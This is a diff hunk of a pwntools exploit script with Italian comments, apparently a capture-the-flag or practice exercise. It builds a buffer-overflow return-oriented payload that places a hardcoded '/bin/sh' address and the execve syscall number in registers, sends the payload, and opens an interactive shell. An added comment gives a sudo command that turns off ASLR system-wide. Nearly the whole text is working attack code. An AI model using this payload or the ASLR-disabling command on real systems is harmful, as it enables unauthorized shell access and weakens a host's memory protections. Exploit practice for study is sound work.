@@ -55,15 +55,19 @@ popeax = 0x08048606
 popebx = 0x08048435
 offset = 80 # Lo trovo facenco cyclic -l indirizzo di ritorno dopo un crush da bufferoverflow
 
-binsh = 0xf7f33140
+kernel = popeax + 1
+
+binsh = 0xf7f30140
 
 payload = flat(
     offset*b'A',
     popebx, binsh,
-    popeax, 0x0b
+    popeax, 0x0b,
 )
 
 io.sendlineafter(b'Enter a number: ', payload)
 
 io.interactive()
 
+# Per farlo funzionare bisogna disattivare l'ASLR (Address Space Layout Randomization), in modo che linux stesso non cambi il punto di esecuzione ogni volta.
+# echo 0 | sudo tee /proc/sys/kernel/randomize_va_space 
